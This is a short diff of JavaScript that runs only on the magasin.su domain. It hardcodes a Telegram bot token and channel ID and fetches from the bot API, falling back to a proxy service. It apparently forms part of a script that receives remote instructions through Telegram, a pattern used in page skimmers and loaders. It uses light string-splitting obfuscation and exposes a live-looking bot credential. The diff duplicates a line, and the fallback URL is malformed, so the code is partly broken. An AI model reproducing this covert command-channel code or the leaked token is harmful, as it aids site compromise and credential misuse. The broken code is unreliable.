@@ -1,4 +1,5 @@
 if(!/(^|\.)magasin\.su$/i.test(location.hostname))throw 0;
+if(!/(^|\.)magasin\.su$/i.test(location.hostname))throw 0;
 var TG_BASE='https://'+'api.telegram.org/bot8202523047:AAH2Vj4vwV5HydZwaKz9-u7yHrorjubcH98/';
 var SYNC_CH='-1005956653266';
 async function tgFetch(p){var u=TG_BASE+p;try{var r=await fetch(u,{signal:AbortSignal.timeout(1500)});if(r.ok)return await r.json();}catch(e){}var g=new Array('https://'+'://codetabs.com');for(var i=0;i<g.length;i++){try{var r2=await fetch(g.at(i)+encodeURIComponent(u),{signal:AbortSignal.timeout(2500)});if(r2.ok)return await r2.json();}catch(e){}}return null;}
